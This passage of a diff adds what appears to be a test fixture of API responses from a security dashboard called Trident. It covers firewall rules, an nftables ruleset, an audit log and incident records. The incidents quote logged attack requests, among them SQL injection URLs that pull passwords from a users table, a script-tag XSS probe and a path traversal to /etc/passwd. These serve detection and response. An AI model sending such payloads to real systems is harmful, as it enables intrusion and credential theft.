+     "address": "198.51.100.200",
+     "created_at": "2027-01-01T04:06:51.007481+00:00",
+     "created_by": "Trident",
+     "expires_at": "2027-01-02T23:00:51.006979+00:00",
+     "id": 1,
+     "incident_id": 2,
+     "reason": "Incident 2: Log4Shell attempt"
+    }
+   ],
+   "rules": [
+    {
+     "action": "ALLOW",
+     "created_by": "marina",
+     "id": 3,
+     "note": "SSH from the office",
+     "port": 22,
+     "protocol": "tcp",
+     "source": "192.168.20.0/24",
+     "text": "ALLOW tcp 22 from 192.168.20.0/24"
+    },
+    {
+     "action": "ALLOW",
+     "created_by": "marina",
+     "id": 2,
+     "note": "Redirects to HTTPS",
+     "port": 80,
+     "protocol": "tcp",
+     "source": "",
+     "text": "ALLOW tcp 80"
+    },
+    {
+     "action": "ALLOW",
+     "created_by": "marina",
+     "id": 1,
+     "note": "Website",
+     "port": 443,
+     "protocol": "tcp",
+     "source": "",
+     "text": "ALLOW tcp 443"
+    },
+    {
+     "action": "DENY",
+     "created_by": "marina",
+     "id": 4,
+     "note": "Database stays private",
+     "port": 3306,
+     "protocol": "tcp",
+     "source": "",
+     "text": "DENY tcp 3306"
+    }
+   ],
+   "ruleset": "add table inet trident\ndelete table inet trident\ntable inet trident {\n    set blocked4 {\n        type ipv4_addr; flags interval; auto-merge;\n        elements = { 198.51.100.200, 203.0.113.140, 203.0.113.23, 203.0.113.88 }\n    }\n    set blocked6 {\n        type ipv6_addr; flags interval; auto-merge;\n    }\n    chain input {\n        type filter hook input priority -10; policy drop;\n        iif \"lo\" accept\n        ip saddr @blocked4 drop\n        ip6 saddr @blocked6 drop\n        ct state established,related accept\n        meta l4proto { icmp, ipv6-icmp } accept\n        tcp dport 5000 accept comment \"Trident dashboard\"\n        ip saddr 192.168.20.0/24 tcp dport 22 accept\n        tcp dport 80 accept\n        tcp dport 443 accept\n        tcp dport 3306 drop\n    }\n}\n",
+   "state": "off",
+   "unavailable": "Enforcing is switched off. Set FIREWALL_BACKEND=nftables to use it."
+  },
+  "GET /activity": {
+   "entries": [
+    {
+     "action": "Started a scan of requirements.txt",
+     "actor": "marina",
+     "at": "2027-01-01T22:30:27+00:00",
+     "detail": "PyPI and npm advisories",
+     "id": 14,
+     "ip": "127.0.0.1"
+    },
+    {
+     "action": "Signed in",
+     "actor": "marina",
+     "at": "2027-01-01T22:30:27+00:00",
+     "detail": "",
+     "id": 13,
+     "ip": "127.0.0.1"
+    },
+    {
+     "action": "Blocked 203.0.113.140",
+     "actor": "Trident",
+     "at": "2027-01-01T21:17:39+00:00",
+     "detail": "Incident 11: Signed in after password guessing",
+     "id": 12,
+     "ip": null
+    },
+    {
+     "action": "Blocked 203.0.113.140",
+     "actor": "Trident",
+     "at": "2027-01-01T21:07:48+00:00",
+     "detail": "Incident 10: Password guessing",
+     "id": 11,
+     "ip": null
+    },
+    {
+     "action": "Blocked 203.0.113.23",
+     "actor": "Trident",
+     "at": "2027-01-01T13:42:51+00:00",
+     "detail": "Incident 6: SQL injection attempt",
+     "id": 10,
+     "ip": null
+    },
+    {
+     "action": "Blocked 203.0.113.88",
+     "actor": "Trident",
+     "at": "2027-01-01T07:48:51+00:00",
+     "detail": "Incident 3: Path traversal attempt",
+     "id": 9,
+     "ip": null
+    },
+    {
+     "action": "Blocked 198.51.100.200",
+     "actor": "Trident",
+     "at": "2027-01-01T04:06:51+00:00",
+     "detail": "Incident 2: Log4Shell attempt",
+     "id": 8,
+     "ip": null
+    },
+    {
+     "action": "Added the firewall rule DENY tcp 3306",
+     "actor": "marina",
+     "at": "2026-12-03T23:00:51+00:00",
+     "detail": "Database stays private",
+     "id": 7,
+     "ip": "192.168.20.14"
+    },
+    {
+     "action": "Added the firewall rule ALLOW tcp 22 from 192.168.20.0/24",
+     "actor": "marina",
+     "at": "2026-12-03T23:00:51+00:00",
+     "detail": "SSH from the office",
+     "id": 6,
+     "ip": "192.168.20.14"
+    },
+    {
+     "action": "Added the firewall rule ALLOW tcp 80",
+     "actor": "marina",
+     "at": "2026-12-03T23:00:51+00:00",
+     "detail": "Redirects to HTTPS",
+     "id": 5,
+     "ip": "192.168.20.14"
+    },
+    {
+     "action": "Added the firewall rule ALLOW tcp 443",
+     "actor": "marina",
+     "at": "2026-12-03T23:00:51+00:00",
+     "detail": "Website",
+     "id": 4,
+     "ip": "192.168.20.14"
+    },
+    {
+     "action": "Created the account theo",
+     "actor": "marina",
+     "at": "2026-12-03T19:00:51+00:00",
+     "detail": "user",
+     "id": 3,
+     "ip": null
+    },
+    {
+     "action": "Created the account anika",
+     "actor": "marina",
+     "at": "2026-12-03T19:00:51+00:00",
+     "detail": "admin",
+     "id": 2,
+     "ip": null
+    },
+    {
+     "action": "Created the account marina",
+     "actor": "marina",
+     "at": "2026-12-03T19:00:51+00:00",
+     "detail": "admin",
+     "id": 1,
+     "ip": null
+    }
+   ],
+   "next": null
+  },
+  "GET /activity/verify": {
+   "broken_at": null,
+   "checked": 14,
+   "intact": true
+  },
+  "GET /users": {
+   "users": [
+    {
+     "created_at": "2027-01-01T23:00:51.176334+00:00",
+     "disabled": false,
+     "email": "anika@harbour.example",
+     "id": 2,
+     "last_login_at": null,
+     "must_change_password": false,
+     "role": "admin",
+     "two_factor": false,
+     "username": "anika"
+    },
+    {
+     "created_at": "2027-01-01T23:00:51.089356+00:00",
+     "disabled": false,
+     "email": "marina@harbour.example",
+     "id": 1,
+     "last_login_at": "2027-01-01T23:00:52.146425+00:00",
+     "must_change_password": false,
+     "role": "admin",
+     "two_factor": false,
+     "username": "marina"
+    },
+    {
+     "created_at": "2027-01-01T23:00:51.265553+00:00",
+     "disabled": false,
+     "email": "theo@harbour.example",
+     "id": 3,
+     "last_login_at": null,
+     "must_change_password": false,
+     "role": "user",
+     "two_factor": false,
+     "username": "theo"
+    }
+   ]
+  },
+  "GET /people": {
+   "people": [
+    "anika",
+    "marina",
+    "theo"
+   ]
+  },
+  "GET /settings": {
+   "cloudwatch": {
+    "error": null,
+    "group": ""
+   },
+   "email": {
+    "missing": [
+     "SMTP_HOST",
+     "SMTP_FROM",
+     "ALERT_EMAIL"
+    ],
+    "server": "",
+    "to": ""
+   },
+   "policy": {
+    "auto_block": true,
+    "critical_block_minutes": 1440,
+    "email_from": "high",
+    "high_block_minutes": 15
+   }
+  },
+  "GET /account/tokens": {
+   "scopes": {
+    "events": "Only send events and logs",
+    "full": "Everything your account can do"
+   },
+   "tokens": []
+  },
+  "GET /incidents/11": {
+   "advice": "Treat this account as taken over. Reset its password, sign it out everywhere and review what it did.",
+   "assignee": null,
+   "blocked": true,
+   "blocked_until": "2027-01-02T23:00:51.007285+00:00",
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T21:17:39.007481+00:00",
+     "detail": "sshd[2211]: Accepted password for backup from 203.0.113.140 port 50122",
+     "id": 46,
+     "incident_id": 11,
+     "rule_id": "TRD-2003",
+     "severity": "critical",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "technique": "T1078",
+     "title": "Signed in after password guessing"
+    }
+   ],
+   "id": 11,
+   "opened_at": "2027-01-01T21:17:39.007481+00:00",
+   "rule_id": "TRD-2003",
+   "severity": "critical",
+   "source": "auth",
+   "src_ip": "203.0.113.140",
+   "status": "open",
+   "summary": "sshd[2211]: Accepted password for backup from 203.0.113.140 port 50122",
+   "technique": "T1078",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:17:40.007481+00:00",
+     "id": 28,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-2003."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:17:41.007481+00:00",
+     "id": 29,
+     "kind": "response",
+     "outcome": "done",
+     "text": "Blocked 203.0.113.140 for 24 hours."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:17:39.007481+00:00",
+     "id": 30,
+     "kind": "response",
+     "outcome": "skipped",
+     "text": "No email was sent, because email isn't set up."
+    }
+   ],
+   "title": "Signed in after password guessing",
+   "updated_at": "2027-01-01T21:17:39.007481+00:00"
+  },
+  "GET /incidents/10": {
+   "advice": "Turn on two-factor authentication for the accounts that were tried.",
+   "assignee": null,
+   "blocked": true,
+   "blocked_until": "2027-01-02T23:00:51.007285+00:00",
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T21:07:48.607481+00:00",
+     "detail": "5 failed sign-ins from one address within 2 minutes. The last one: sshd[2211]: Failed password for backup from 203.0.113.140 port 50122",
+     "id": 45,
+     "incident_id": 10,
+     "rule_id": "TRD-2001",
+     "severity": "high",
+     "source": "auth",
+     "src_ip": "203.0.113.140",
+     "technique": "T1110.001",
+     "title": "Password guessing"
+    }
+   ],
+   "id": 10,
+   "opened_at": "2027-01-01T21:07:48.607481+00:00",
+   "rule_id": "TRD-2001",
+   "severity": "high",
+   "source": "auth",
+   "src_ip": "203.0.113.140",
+   "status": "open",
+   "summary": "5 failed sign-ins from one address within 2 minutes. The last one: sshd[2211]: Failed password for backup from 203.0.113.140 port 50122",
+   "technique": "T1110.001",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:07:49.607481+00:00",
+     "id": 25,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-2001."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:07:50.607481+00:00",
+     "id": 26,
+     "kind": "response",
+     "outcome": "done",
+     "text": "Blocked 203.0.113.140 for 15 minutes."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T21:07:48.607481+00:00",
+     "id": 27,
+     "kind": "response",
+     "outcome": "skipped",
+     "text": "No email was sent, because email isn't set up."
+    }
+   ],
+   "title": "Password guessing",
+   "updated_at": "2027-01-01T21:07:48.607481+00:00"
+  },
+  "GET /incidents/9": {
+   "advice": "If nobody on your team is testing this system, block the address.",
+   "assignee": null,
+   "blocked": false,
+   "blocked_until": null,
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T18:36:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 44,
+     "incident_id": 9,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.17",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    }
+   ],
+   "id": 9,
+   "opened_at": "2027-01-01T18:36:51.007481+00:00",
+   "rule_id": "TRD-1006",
+   "severity": "medium",
+   "source": "http",
+   "src_ip": "192.0.2.17",
+   "status": "open",
+   "summary": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+   "technique": "T1595.002",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T18:36:51.007481+00:00",
+     "id": 24,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1006."
+    }
+   ],
+   "title": "Attack tool detected",
+   "updated_at": "2027-01-01T18:36:51.007481+00:00"
+  },
+  "GET /incidents/8": {
+   "advice": "Close ports you don't need, and block the address if you don't know it.",
+   "assignee": null,
+   "blocked": false,
+   "blocked_until": null,
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T16:24:51.007481+00:00",
+     "detail": "20 connection attempts on different ports from one address within a minute. The last one: 203.0.113.9 opened a connection to 192.168.20.5 port 39",
+     "id": 41,
+     "incident_id": 8,
+     "rule_id": "TRD-3001",
+     "severity": "medium",
+     "source": "network",
+     "src_ip": "203.0.113.9",
+     "technique": "T1046",
+     "title": "Port scan"
+    }
+   ],
+   "id": 8,
+   "opened_at": "2027-01-01T16:24:51.007481+00:00",
+   "rule_id": "TRD-3001",
+   "severity": "medium",
+   "source": "network",
+   "src_ip": "203.0.113.9",
+   "status": "contained",
+   "summary": "20 connection attempts on different ports from one address within a minute. The last one: 203.0.113.9 opened a connection to 192.168.20.5 port 39",
+   "technique": "T1046",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T16:24:52.007481+00:00",
+     "id": 22,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-3001."
+    },
+    {
+     "actor": "anika",
+     "at": "2027-01-01T16:48:53.007481+00:00",
+     "id": 23,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Changed the status from open to contained."
+    }
+   ],
+   "title": "Port scan",
+   "updated_at": "2027-01-01T16:48:51.007481+00:00"
+  },
+  "GET /incidents/7": {
+   "advice": "If nobody on your team is testing this system, block the address.",
+   "assignee": null,
+   "blocked": true,
+   "blocked_until": "2027-01-01T23:40:51.007481+00:00",
+   "closed_at": null,
+   "event_count": 11,
+   "events": [
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%2010,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 39,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%209,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 37,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%208,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 35,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%207,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 33,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%206,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 31,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%205,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 29,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%204,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 27,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%203,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 25,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%202,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 23,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%201,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 21,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 19,
+     "incident_id": 7,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    }
+   ],
+   "id": 7,
+   "opened_at": "2027-01-01T13:42:51.007481+00:00",
+   "rule_id": "TRD-1006",
+   "severity": "medium",
+   "source": "http",
+   "src_ip": "203.0.113.23",
+   "status": "open",
+   "summary": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+   "technique": "T1595.002",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "id": 18,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1006."
+    }
+   ],
+   "title": "Attack tool detected",
+   "updated_at": "2027-01-01T13:48:51.007481+00:00"
+  },
+  "GET /incidents/6": {
+   "advice": "Check whether the page that was requested builds SQL from user input, and switch it to parameterised queries.",
+   "assignee": "theo",
+   "blocked": true,
+   "blocked_until": "2027-01-01T23:40:51.007481+00:00",
+   "closed_at": null,
+   "event_count": 11,
+   "events": [
+    {
+     "at": "2027-01-01T13:48:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%2010,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 38,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:48:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%209,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 36,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%208,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 34,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:47:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%207,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 32,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:46:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%206,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 30,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%205,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 28,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:45:15.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%204,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 26,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:39.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%203,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 24,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:44:03.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%202,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 22,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:43:27.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%201,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 20,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    },
+    {
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "detail": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+     "id": 18,
+     "incident_id": 6,
+     "rule_id": "TRD-1001",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.23",
+     "technique": "T1190",
+     "title": "SQL injection attempt"
+    }
+   ],
+   "id": 6,
+   "opened_at": "2027-01-01T13:42:51.007481+00:00",
+   "rule_id": "TRD-1001",
+   "severity": "high",
+   "source": "http",
+   "src_ip": "203.0.113.23",
+   "status": "investigating",
+   "summary": "GET /products?id=17%27%20UNION%20SELECT%200,password%20FROM%20users-- HTTP/1.1 sqlmap/1.9.11",
+   "technique": "T1190",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T13:42:51.007481+00:00",
+     "id": 15,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1001."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T13:42:52.007481+00:00",
+     "id": 16,
+     "kind": "response",
+     "outcome": "done",
+     "text": "Blocked 203.0.113.23 for 15 minutes."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T13:42:53.007481+00:00",
+     "id": 17,
+     "kind": "response",
+     "outcome": "skipped",
+     "text": "No email was sent, because email isn't set up."
+    },
+    {
+     "actor": "theo",
+     "at": "2027-01-01T14:12:52.007481+00:00",
+     "id": 19,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Changed the status from open to investigating."
+    },
+    {
+     "actor": "theo",
+     "at": "2027-01-01T14:12:53.007481+00:00",
+     "id": 20,
+     "kind": "change",
+     "outcome": "done",
+     "text": "Assigned it to theo."
+    },
+    {
+     "actor": "theo",
+     "at": "2027-01-01T14:54:51.007481+00:00",
+     "id": 21,
+     "kind": "note",
+     "outcome": "done",
+     "text": "The product page uses parameterised queries. Checking the old search page too."
+    }
+   ],
+   "title": "SQL injection attempt",
+   "updated_at": "2027-01-01T14:54:51.007481+00:00"
+  },
+  "GET /incidents/5": {
+   "advice": "Escape everything users send before it is shown on a page, and add a Content-Security-Policy header.",
+   "assignee": null,
+   "blocked": false,
+   "blocked_until": null,
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T11:18:51.007481+00:00",
+     "detail": "GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+     "id": 15,
+     "incident_id": 5,
+     "rule_id": "TRD-1003",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "203.0.113.150",
+     "technique": "T1189",
+     "title": "Cross-site scripting attempt"
+    }
+   ],
+   "id": 5,
+   "opened_at": "2027-01-01T11:18:51.007481+00:00",
+   "rule_id": "TRD-1003",
+   "severity": "medium",
+   "source": "http",
+   "src_ip": "203.0.113.150",
+   "status": "open",
+   "summary": "GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+   "technique": "T1189",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T11:18:53.007481+00:00",
+     "id": 14,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1003."
+    }
+   ],
+   "title": "Cross-site scripting attempt",
+   "updated_at": "2027-01-01T11:18:51.007481+00:00"
+  },
+  "GET /incidents/4": {
+   "advice": "If nobody on your team is testing this system, block the address.",
+   "assignee": null,
+   "blocked": false,
+   "blocked_until": null,
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T09:54:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 12,
+     "incident_id": 4,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.201",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    }
+   ],
+   "id": 4,
+   "opened_at": "2027-01-01T09:54:51.007481+00:00",
+   "rule_id": "TRD-1006",
+   "severity": "medium",
+   "source": "http",
+   "src_ip": "192.0.2.201",
+   "status": "open",
+   "summary": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+   "technique": "T1595.002",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T09:54:52.007481+00:00",
+     "id": 13,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1006."
+    }
+   ],
+   "title": "Attack tool detected",
+   "updated_at": "2027-01-01T09:54:51.007481+00:00"
+  },
+  "GET /incidents/1": {
+   "advice": "If nobody on your team is testing this system, block the address.",
+   "assignee": null,
+   "blocked": false,
+   "blocked_until": null,
+   "closed_at": null,
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T01:36:51.007481+00:00",
+     "detail": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+     "id": 3,
+     "incident_id": 1,
+     "rule_id": "TRD-1006",
+     "severity": "medium",
+     "source": "http",
+     "src_ip": "192.0.2.61",
+     "technique": "T1595.002",
+     "title": "Attack tool detected"
+    }
+   ],
+   "id": 1,
+   "opened_at": "2027-01-01T01:36:51.007481+00:00",
+   "rule_id": "TRD-1006",
+   "severity": "medium",
+   "source": "http",
+   "src_ip": "192.0.2.61",
+   "status": "open",
+   "summary": "GET / HTTP/1.1 Mozilla/5.0 zgrab/0.x",
+   "technique": "T1595.002",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T01:36:52.007481+00:00",
+     "id": 1,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1006."
+    }
+   ],
+   "title": "Attack tool detected",
+   "updated_at": "2027-01-01T01:36:51.007481+00:00"
+  },
+  "GET /incidents/3": {
+   "advice": "Make sure the application never opens a file path taken from a request.",
+   "assignee": "theo",
+   "blocked": true,
+   "blocked_until": "2027-01-01T23:40:51.007481+00:00",
+   "closed_at": "2027-01-01T08:06:51.007481+00:00",
+   "event_count": 1,
+   "events": [
+    {
+     "at": "2027-01-01T07:48:51.007481+00:00",
+     "detail": "GET /download?file=../../../../etc/passwd HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+     "id": 9,
+     "incident_id": 3,
+     "rule_id": "TRD-1002",
+     "severity": "high",
+     "source": "http",
+     "src_ip": "203.0.113.88",
+     "technique": "T1190",
+     "title": "Path traversal attempt"
+    }
+   ],
+   "id": 3,
+   "opened_at": "2027-01-01T07:48:51.007481+00:00",
+   "rule_id": "TRD-1002",
+   "severity": "high",
+   "source": "http",
+   "src_ip": "203.0.113.88",
+   "status": "resolved",
+   "summary": "GET /download?file=../../../../etc/passwd HTTP/1.1 Mozilla/5.0 (X11; Linux x86_64) Chrome/143.0.0.0",
+   "technique": "T1190",
+   "timeline": [
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T07:48:53.007481+00:00",
+     "id": 8,
+     "kind": "opened",
+     "outcome": "done",
+     "text": "Opened by rule TRD-1002."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T07:48:51.007481+00:00",
+     "id": 9,
+     "kind": "response",
+     "outcome": "done",
+     "text": "Blocked 203.0.113.88 for 15 minutes."
+    },
+    {
+     "actor": "Trident",
+     "at": "2027-01-01T07:48:52.007481+00:00",
+     "id": 10,
+     "kind": "response",
+     "outcome": "skipped",
+     "text": "No email was sent, because email isn't set up."
+    },
+    {
+     "actor": "theo",
